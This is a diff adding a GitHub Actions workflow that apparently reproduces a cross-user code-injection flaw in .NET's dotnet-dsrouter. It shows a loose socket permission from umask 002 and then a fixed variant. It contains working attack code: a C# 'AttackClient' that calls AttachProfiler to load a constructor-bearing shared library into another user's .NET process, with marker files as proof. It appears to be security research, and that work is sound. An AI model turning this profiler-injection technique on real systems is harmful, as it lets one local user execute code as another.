@@ -1,0 +1,289 @@
+name: v5-e017-r1
+on:
+  push:
+    paths:
+      - '.github/workflows/v5-e017-r1.yml'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  ipc-route:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: |
+            10.0.405
+            11.0.101
+      - name: Synthetic local IPC route probe
+        shell: bash
+        run: |
+          set -euo pipefail
+          export DOTNET_CLI_TELEMETRY_OPTOUT=1
+          DOTNET_BIN="$(command -v dotnet)"
+          echo "TOOLCHAIN dotnet=$DOTNET_BIN"
+          dotnet --version
+
+          sudo groupadd -f v5e017g
+          id v5e017a >/dev/null 2>&1 || sudo useradd -m -g v5e017g -s /bin/bash v5e017a
+          id v5e017b >/dev/null 2>&1 || sudo useradd -m -g v5e017g -s /bin/bash v5e017b
+          uid_a="$(id -u v5e017a)"; uid_b="$(id -u v5e017b)"
+          echo "USERS a=$uid_a($(id -gn v5e017a)) b=$uid_b($(id -gn v5e017b))"
+          echo "UMASK default=$(umask 0022; umask)"
+
+          W=/tmp/v5e017
+          OUT="$W/out"
+          sudo rm -rf "$W"
+          sudo mkdir -p "$OUT" "$W/b" "$W/src/runtimeapp" "$W/src/attack" "$W/clientbin" "$W/runtimebin" "$W/tools"
+          sudo chown "$(id -u):$(id -g)" "$W" "$W/src" "$W/src/runtimeapp" "$W/src/attack" "$W/clientbin" "$W/runtimebin" "$W/tools"
+          sudo chown "v5e017a:v5e017g" "$OUT"
+          sudo chown "v5e017b:v5e017g" "$W/b"
+          sudo chmod 755 "$W" "$W/b" "$W/src" "$W/clientbin" "$W/runtimebin"
+          sudo chmod 1777 "$OUT"
+          sudo chmod -R a+rX "$W/src"
+
+          cat > "$OUT/bridge.py" <<'PY'
+          import os, socket, sys, threading
+          port = int(sys.argv[1]); target = sys.argv[2]
+          srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+          srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+          srv.bind(("127.0.0.1", port)); srv.listen(1)
+          print("BRIDGE_READY port=%d" % port, flush=True)
+          conn, _ = srv.accept()
+          print("BRIDGE_ACCEPT", flush=True)
+          uds = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+          uds.connect(target)
+          def pump(src, dst):
+              try:
+                  while True:
+                      data = src.recv(65536)
+                      if not data:
+                          break
+                      dst.sendall(data)
+              except Exception:
+                  pass
+              finally:
+                  try: dst.shutdown(socket.SHUT_WR)
+                  except Exception: pass
+          t1 = threading.Thread(target=pump, args=(conn, uds), daemon=True)
+          t2 = threading.Thread(target=pump, args=(uds, conn), daemon=True)
+          t1.start(); t2.start(); t1.join(); t2.join()
+          print("BRIDGE_DONE", flush=True)
+          PY
+          sudo chmod a+r "$OUT/bridge.py"
+
+          cat > "$W/src/runtimeapp/ProbeRuntime.csproj" <<'XML'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <OutputType>Exe</OutputType>
+              <TargetFramework>net11.0</TargetFramework>
+              <Nullable>enable</Nullable>
+              <ImplicitUsings>enable</ImplicitUsings>
+            </PropertyGroup>
+          </Project>
+          XML
+          cat > "$W/src/runtimeapp/Program.cs" <<'CS'
+          Console.WriteLine($"READY pid={Environment.ProcessId} uid={Environment.UserName}");
+          Thread.Sleep(TimeSpan.FromMinutes(8));
+          CS
+          dotnet publish "$W/src/runtimeapp/ProbeRuntime.csproj" -c Release -o "$W/runtimebin"
+          sudo chmod -R a+rX "$W/runtimebin"
+
+          dotnet new console -n AttackClient -o "$W/src/attack" --framework net11.0
+          dotnet add "$W/src/attack/AttackClient.csproj" package Microsoft.Diagnostics.NETCore.Client --version 0.2.750501
+          cat > "$W/src/attack/Program.cs" <<'CS'
+          using Microsoft.Diagnostics.NETCore.Client;
+          if (args.Length < 2)
+          {
+              Console.WriteLine("USAGE pid path");
+              return 2;
+          }
+          int pid = int.Parse(args[0]);
+          string lib = args[1];
+          Guid guid = Guid.Parse("11111111-1111-1111-1111-111111111111");
+          try
+          {
+              DiagnosticsClient client = new(pid);
+              client.AttachProfiler(TimeSpan.FromSeconds(15), guid, lib);
+              Console.WriteLine($"ATTACH_RETURNED target={pid} uid={Environment.UserName} lib={lib}");
+          }
+          catch (Exception ex)
+          {
+              Console.WriteLine($"ATTACH_EXCEPTION target={pid} uid={Environment.UserName} type={ex.GetType().Name} message={ex.Message}");
+          }
+          return 0;
+          CS
+          dotnet publish "$W/src/attack/AttackClient.csproj" -c Release -o "$W/clientbin"
+          sudo chmod -R a+rX "$W/clientbin"
+
+          cat > "$W/src/probe.c" <<'C'
+          #define _GNU_SOURCE
+          #include <fcntl.h>
+          #include <stdio.h>
+          #include <string.h>
+          #include <sys/types.h>
+          #include <unistd.h>
+          static void mark(const char *tag, const char *file)
+          {
+              char buf[512];
+              int n = snprintf(buf, sizeof(buf), "%s uid=%u euid=%u gid=%u pid=%d\n", tag, (unsigned)getuid(), (unsigned)geteuid(), (unsigned)getgid(), (int)getpid());
+              int fd = open(file, O_WRONLY | O_CREAT | O_APPEND, 0644);
+              if (fd >= 0) { (void)write(fd, buf, (size_t)n); close(fd); }
+              (void)write(2, buf, (size_t)n);
+          }
+          __attribute__((constructor)) static void init(void)
+          {
+              mark("CTOR", "/tmp/v5e017/out/ctor.marker");
+          }
+          __attribute__((visibility("default"))) int DllGetClassObject(void *a, void *b, void **c)
+          {
+              (void)a; (void)b;
+              if (c) *c = NULL;
+              mark("DLLGETCLASSOBJECT", "/tmp/v5e017/out/dllgetclassobject.marker");
+              return 0x80004002;
+          }
+          C
+          gcc -shared -fPIC -O2 -o "$W/libprobe.so" "$W/src/probe.c"
+          sudo install -o v5e017b -g v5e017g -m 0755 "$W/libprobe.so" "$W/b/libprobe.so"
+
+          dotnet tool install --tool-path "$W/tools" dotnet-dsrouter --version 10.0.750501
+          sudo chmod -R a+rX "$W/tools"
+
+          start_runtime() {
+            local instance="$1"
+            sudo -u v5e017a env TMPDIR=/tmp HOME=/home/v5e017a DOTNET_ROOT="${DOTNET_ROOT:-}" DOTNET_BIN="$DOTNET_BIN" \
+              bash -c "nohup \"\$DOTNET_BIN\" $W/runtimebin/ProbeRuntime.dll > $OUT/runtime-$instance.log 2>&1 & echo \$! > $OUT/runtime-$instance.pid"
+            for i in $(seq 1 80); do
+              local rs rpid
+              rs="$(sudo find /tmp -maxdepth 1 -user v5e017a -name 'dotnet-diagnostic-*' ! -name 'dotnet-diagnostic-dsrouter-*' -printf '%T@ %p\n' 2>/dev/null | sort -nr | head -1 | awk '{print $2}')"
+              if [ -n "$rs" ]; then
+                rpid="$(cat "$OUT/runtime-$instance.pid")"
+                if grep -q "pid=$rpid" "$OUT/runtime-$instance.log" 2>/dev/null; then
+                  echo "$rs" > "$OUT/runtime-$instance.sock"
+                  echo "RUNTIME_$instance pid=$rpid sock=$rs mode=$(sudo stat -c %a "$rs")"
+                  return 0
+                fi
+              fi
+              sleep 0.25
+            done
+            return 1
+          }
+          start_runtime one
+
+          sudo -u v5e017a env HOME=/home/v5e017a bash -c "nohup python3 $OUT/bridge.py 9000 $(cat "$OUT/runtime-one.sock") > $OUT/bridge-one.log 2>&1 & echo \$! > $OUT/bridge-one.pid"
+          for i in $(seq 1 40); do grep -q BRIDGE_READY "$OUT/bridge-one.log" 2>/dev/null && break; sleep 0.25; done
+          cat "$OUT/bridge-one.log"
+
+          sudo -u v5e017a env TMPDIR=/tmp HOME=/home/v5e017a DOTNET_ROOT="${DOTNET_ROOT:-}" PATH="$PATH" \
+            bash -c "umask 002; nohup $W/tools/dotnet-dsrouter server-client --tcp-client 127.0.0.1:9000 > $OUT/router-one.log 2>&1 & echo \$! > $OUT/router-one.pid"
+          SOCK=""
+          for i in $(seq 1 80); do
+            SOCK="$(sudo find /tmp -maxdepth 1 -user v5e017a -name 'dotnet-diagnostic-dsrouter-*' -print -quit 2>/dev/null || true)"
+            [ -n "$SOCK" ] && break
+            sleep 0.25
+          done
+          echo "ROUTER_SOCK=$SOCK mode=$(sudo stat -c %a "$SOCK") owner=$(sudo stat -c %U "$SOCK") group=$(sudo stat -c %G "$SOCK")"
+          ROUTER_PID="$(basename "$SOCK" | sed -E 's/^dotnet-diagnostic-dsrouter-([0-9]+)-.*/\1/')"
+          echo "ROUTER_PID=$ROUTER_PID"
+          [ -n "$ROUTER_PID" ]
+
+          set +e
+          sudo -u v5e017b env TMPDIR=/tmp HOME=/home/v5e017b DOTNET_ROOT="${DOTNET_ROOT:-}" PATH="$PATH" \
+            "$DOTNET_BIN" "$W/clientbin/AttackClient.dll" "$ROUTER_PID" "$W/b/libprobe.so" > "$OUT/attack-b.log" 2>&1
+          echo "ATTACK_B_RC=$?"; cat "$OUT/attack-b.log"
+          set -e
+          sleep 3
+          echo "--- markers ---"
+          sudo ls -l "$OUT"/*.marker 2>/dev/null || true
+          sudo cat "$OUT/ctor.marker" 2>/dev/null || true
+          sudo cat "$OUT/dllgetclassobject.marker" 2>/dev/null || true
+          echo "RUNTIME_PID_ONE=$(cat "$OUT/runtime-one.pid")"
+
+          sudo mkdir -p /tmp/v5e017-default
+          sudo chown v5e017a:v5e017g /tmp/v5e017-default
+          sudo chmod 755 /tmp/v5e017-default
+          sudo -u v5e017a env TMPDIR=/tmp/v5e017-default HOME=/home/v5e017a DOTNET_ROOT="${DOTNET_ROOT:-}" PATH="$PATH" \
+            bash -c "nohup $W/tools/dotnet-dsrouter server-client --tcp-client 127.0.0.1:9999 > $OUT/router-default.log 2>&1 & echo \$! > $OUT/router-default.pid"
+          DEFAULT=""
+          for i in $(seq 1 80); do
+            DEFAULT="$(sudo find /tmp/v5e017-default -maxdepth 1 -name 'dotnet-diagnostic-dsrouter-*' -print -quit 2>/dev/null || true)"
+            [ -n "$DEFAULT" ] && break
+            sleep 0.25
+          done
+          echo "DEFAULT_SOCK=$DEFAULT mode=$(sudo stat -c %a "$DEFAULT") owner=$(sudo stat -c %U "$DEFAULT") group=$(sudo stat -c %G "$DEFAULT")"
+          set +e
+          sudo -u v5e017b env HOME=/home/v5e017b python3 "$OUT/connect.py" "$DEFAULT"
+          set -e
+          echo "DEFAULT_UMASK=$(umask 0022; umask)"
+
+          start_runtime two
+          sudo -u v5e017a env HOME=/home/v5e017a bash -c "nohup python3 $OUT/bridge.py 9001 $(cat "$OUT/runtime-two.sock") > $OUT/bridge-two.log 2>&1 & echo \$! > $OUT/bridge-two.pid"
+          for i in $(seq 1 40); do grep -q BRIDGE_READY "$OUT/bridge-two.log" 2>/dev/null && break; sleep 0.25; done
+
+          sudo mkdir -p /tmp/v5e017-repair
+          sudo chown v5e017a:v5e017g /tmp/v5e017-repair
+          sudo chmod 755 /tmp/v5e017-repair
+          sudo -u v5e017a env TMPDIR=/tmp/v5e017-repair HOME=/home/v5e017a DOTNET_ROOT="${DOTNET_ROOT:-}" PATH="$PATH" \
+            bash -c "umask 077; nohup $W/tools/dotnet-dsrouter server-client --tcp-client 127.0.0.1:9001 > $OUT/router-repaired.log 2>&1 & echo \$! > $OUT/router-repaired.pid"
+          REPAIR=""
+          for i in $(seq 1 80); do
+            REPAIR="$(sudo find /tmp/v5e017-repair -maxdepth 1 -name 'dotnet-diagnostic-dsrouter-*' -print -quit 2>/dev/null || true)"
+            [ -n "$REPAIR" ] && break
+            sleep 0.25
+          done
+          echo "REPAIRED_SOCK=$REPAIR mode=$(sudo stat -c %a "$REPAIR") owner=$(sudo stat -c %U "$REPAIR") group=$(sudo stat -c %G "$REPAIR")"
+          RPID="$(basename "$REPAIR" | sed -E 's/^dotnet-diagnostic-dsrouter-([0-9]+)-.*/\1/')"
+          echo "REPAIRED_ROUTER_PID=$RPID"
+
+          cat > "$OUT/connect.py" <<'PY'
+          import socket, sys
+          s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+          try:
+              s.connect(sys.argv[1]); print("CONNECT_OK"); s.close()
+          except Exception as e:
+              print("CONNECT_FAIL", type(e).__name__, e)
+          PY
+          sudo chmod a+r "$OUT/connect.py"
+          set +e
+          sudo -u v5e017b env HOME=/home/v5e017b python3 "$OUT/connect.py" "$REPAIR"
+          set -e
+
+          set +e
+          sudo -u v5e017a env TMPDIR=/tmp/v5e017-repair HOME=/home/v5e017a DOTNET_ROOT="${DOTNET_ROOT:-}" PATH="$PATH" \
+            "$DOTNET_BIN" "$W/clientbin/AttackClient.dll" "$RPID" "$W/b/libprobe.so" > "$OUT/legit-a.log" 2>&1
+          echo "LEGIT_A_RC=$?"; cat "$OUT/legit-a.log"
+          set -e
+          sleep 3
+          echo "RUNTIME_PID_TWO=$(cat "$OUT/runtime-two.pid")"
+          echo "--- markers after legit ---"
+          sudo ls -l "$OUT"/*.marker 2>/dev/null || true
+          sudo cat "$OUT/dllgetclassobject.marker" 2>/dev/null | tail -5 || true
+
+          echo "--- router one log ---"; cat "$OUT/router-one.log" || true
+          echo "--- router repaired log ---"; cat "$OUT/router-repaired.log" || true
+          echo "--- runtime one log ---"; head -40 "$OUT/runtime-one.log" || true
+          echo "--- runtime two log ---"; head -40 "$OUT/runtime-two.log" || true
+
+      - name: Collect evidence
+        if: always()
+        shell: bash
+        run: |
+          mkdir -p "$GITHUB_WORKSPACE/v5-e017-out"
+          sudo cp -a /tmp/v5e017/out/. "$GITHUB_WORKSPACE/v5-e017-out/" 2>/dev/null || true
+          sudo chown -R "$(id -u):$(id -g)" "$GITHUB_WORKSPACE/v5-e017-out" 2>/dev/null || true
+      - name: Cleanup
+        if: always()
+        shell: bash
+        run: |
+          set +e
+          for f in /tmp/v5e017/out/*.pid; do [ -f "$f" ] && sudo kill "$(cat "$f")" 2>/dev/null; done
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: v5-e017-r1
+          path: v5-e017-out
+          if-no-files-found: warn
